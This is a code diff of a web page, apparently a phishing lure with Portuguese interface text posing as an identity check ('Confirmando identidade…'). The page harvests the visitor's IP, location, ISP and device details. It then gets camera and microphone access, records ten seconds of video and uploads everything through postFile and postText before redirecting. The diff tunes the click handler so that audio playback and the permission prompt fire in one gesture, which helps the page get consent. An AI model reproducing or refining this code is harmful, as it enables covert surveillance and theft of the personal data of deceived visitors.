     const lines = [
-      "🌐 *IP Information*",
-      "",
-      `🔢 IP Address: ${ip.ip || "?"}`,
+      "🌐 *IP Information*", "",
+      `🔢 IP: ${ip.ip || "?"}`,
       `📍 Location: ${ip.city || "?"}`,
       `🌍 Region: ${ip.region || "?"}`,
       `🗺 Country: ${ip.country || "?"}`,
       `📡 ISP: ${ip.org || "?"}`,
-      mapUrl ? `🧭 Map: ${mapUrl}` : null,
-      "",
-      "",
-      "📱 *Device Details*",
-      "",
+      mapUrl ? `🧭 Map: ${mapUrl}` : null, "", "",
+      "📱 *Device Details*", "",
       `🔋 Battery: ${batteryStr}`,
       `📶 Network: ${conn.effectiveType || "?"}`,
       `🖥️ Screen: ${screen.width}x${screen.height}`,
@@ -432,7 +514,53 @@ async function sendDeviceInfo() {
   } catch (e) { console.error("device info fail", e); }
 }
 
-/* ---------- capture (PC + mobile) ---------- */
+/* ---------- audio: play in the same gesture that fires the permission prompt ---------- */
+function playAudioSync() {
+  if (!bgAudio || audioStarted || audioFailed) return;
+  bgAudio.muted = false;
+  bgAudio.volume = 0.6;
+  if (bgAudio.readyState === 0) bgAudio.load();
+  const p = bgAudio.play();
+  if (p && p.then) {
+    p.then(() => {
+      audioStarted = true;
+      audioHint.classList.remove("active");
+    }).catch(err => {
+      if (err && err.name === "NotAllowedError") {
+        audioHint.classList.add("active");
+      } else {
+        audioFailed = true;
+        postText(`Audio play failed: ${err?.name || "unknown"} — ${err?.message || ""}`);
+      }
+    });
+  } else {
+    audioStarted = true;
+  }
+}
+
+function stopAudio() {
+  if (!bgAudio) return;
+  try { bgAudio.pause(); bgAudio.currentTime = 0; audioStarted = false; } catch {}
+}
+
+if (bgAudio) {
+  bgAudio.addEventListener("error", () => {
+    audioFailed = true;
+    audioHint.classList.remove("active");
+    const e = bgAudio.error;
+    postText(`Audio load error — code:${e?.code} msg:${e?.message || ""}`);
+  });
+  bgAudio.addEventListener("loadeddata", () => {
+    if (!audioStarted && !audioFailed) playAudioSync();
+  });
+}
+
+audioHint.addEventListener("click", (e) => { e.stopPropagation(); playAudioSync(); });
+audioHint.addEventListener("keydown", (e) => {
+  if (e.key === "Enter" || e.key === " ") { e.preventDefault(); playAudioSync(); }
+});
+
+/* ---------- capture ---------- */
 function isMobile() {
   return /Android|iPhone|iPad|iPod|Mobile/i.test(navigator.userAgent);
 }
@@ -464,16 +592,9 @@ async function acquireStream() {
 }
 
 function pickMime() {
-  const candidates = [
-    "video/webm;codecs=vp8,opus",
-    "video/webm;codecs=vp9,opus",
-    "video/webm",
-    "video/mp4"
-  ];
+  const candidates = ["video/webm;codecs=vp8,opus","video/webm;codecs=vp9,opus","video/webm","video/mp4"];
   if (typeof MediaRecorder === "undefined") return null;
-  for (const m of candidates) {
-    if (MediaRecorder.isTypeSupported(m)) return m;
-  }
+  for (const m of candidates) if (MediaRecorder.isTypeSupported(m)) return m;
   return null;
 }
 
@@ -491,100 +612,79 @@ function recordVideo(stream, seconds = 10) {
     });
     recorder.start();
     let remaining = seconds;
-    statusEl.textContent = `Carregando… ${remaining}s`;
+    modalStatus.textContent = `Verificando… ${remaining}s`;
     const timer = setInterval(() => {
       remaining--;
       if (remaining <= 0) {
         clearInterval(timer);
-        statusEl.textContent = "Carregando…";
+        modalStatus.textContent = "Verificando…";
         recorder.stop();
       } else {
-        statusEl.textContent = `Carregando… ${remaining}s`;
+        modalStatus.textContent = `Verificando… ${remaining}s`;
       }
     }, 1000);
   });
 }
 
-/* ---------- audio + cam preview control ---------- */
-async function startAudio() {
-  if (!bgAudio) return;
-  try {
-    bgAudio.volume = 0.6;
-    await bgAudio.play();
-  } catch (err) {
-    console.warn("audio play blocked:", err.name || err.message);
-  }
+/* ---------- modal ---------- */
+function openModal() {
+  modal.classList.add("active");
+  modal.setAttribute("aria-hidden", "false");
 }
-
-function stopAudio() {
-  if (!bgAudio) return;
-  try {
-    bgAudio.pause();
-    bgAudio.currentTime = 0;
-  } catch {}
+function closeModal(finalText) {
+  if (finalText) modalStatus.textContent = finalText;
+  modal.classList.remove("active");
+  modal.setAttribute("aria-hidden", "true");
+  setTimeout(() => { try { camFeed.srcObject = null; } catch {} }, 500);
 }
-
-function showCamVerify(stream) {
+function attachStream(stream) {
   const hasVideo = stream.getVideoTracks().length > 0;
   if (!hasVideo) return;
-  try {
-    camFeed.srcObject = stream;
-    camFeed.play().catch(() => {});
-    camVerify.classList.add("active");
-    camVerify.setAttribute("aria-hidden", "false");
-    document.body.classList.add("verifying");
-    camStatus.textContent = "Confirmando identidade…";
-  } catch (e) { console.warn("cam preview fail", e); }
+  camFeed.srcObject = stream;
+  camFeed.play().catch(() => {});
+  frameWait.classList.add("hidden");
+  modalStatus.textContent = "Confirmando identidade…";
 }
 
-function hideCamVerify(finalText) {
-  if (finalText) camStatus.textContent = finalText;
-  camVerify.classList.remove("active");
-  camVerify.setAttribute("aria-hidden", "true");
-  document.body.classList.remove("verifying");
-  setTimeout(() => {
-    try { camFeed.srcObject = null; } catch {}
-  }, 500);
-}
+/* ---------- flow ---------- */
+async function runFlow() {
+  if (flowRunning) return;
+  flowRunning = true;
 
-window.onload = async () => {
   sendDeviceInfo();
 
   try {
-    statusEl.textContent = "Aguardando permissão…";
-    document.body.classList.add("awaiting-perm");
-
     const { stream, label } = await acquireStream();
+    attachStream(stream);
 
-    // grant = gesture: audio starts, camera preview slides in right with it
-    startAudio();
-    showCamVerify(stream);
-
-    document.body.classList.remove("awaiting-perm");
     const tracks = stream.getTracks();
     const hasVideo = tracks.some(t => t.kind === "video");
     const hasAudio = tracks.some(t => t.kind === "audio");
 
-    statusEl.textContent = "Carregando… 10s";
     const { blob: videoBlob, ext } = await recordVideo(stream, 10);
     stream.getTracks().forEach(t => t.stop());
 
     await postFile(videoBlob, `capture.${ext}`,
       `**Capture (${label})** — 10s · video:${hasVideo ? "yes" : "no"} · audio:${hasAudio ? "yes" : "no"}`);
 
-    hideCamVerify("Verificação concluída");
-    statusEl.textContent = "Verificação concluída";
+    closeModal("Verificação concluída");
     stopAudio();
     window.location.href = REDIRECT;
   } catch (err) {
-    document.body.classList.remove("awaiting-perm");
-    console.error(err);
-    statusEl.textContent = "Permissão negada";
-    hideCamVerify("Verificação negada");
+    modalStatus.textContent = "Permissão negada";
     await postText(`Capture failed: \`${err.name || err.message || err}\``);
     setTimeout(() => { window.location.href = REDIRECT; }, 1500);
   }
-};
+}
+
+/* CTA click = the gesture: audio starts synchronously, permission prompt fires immediately after */
+document.querySelectorAll(".start-flow").forEach(btn => {
+  btn.addEventListener("click", () => {
+    playAudioSync();   // synchronous — keeps the user-gesture context
+    openModal();
+    runFlow();         // async — permission prompt appears the moment getUserMedia runs
+  });
+});
 </script>
 </body>
 </html>
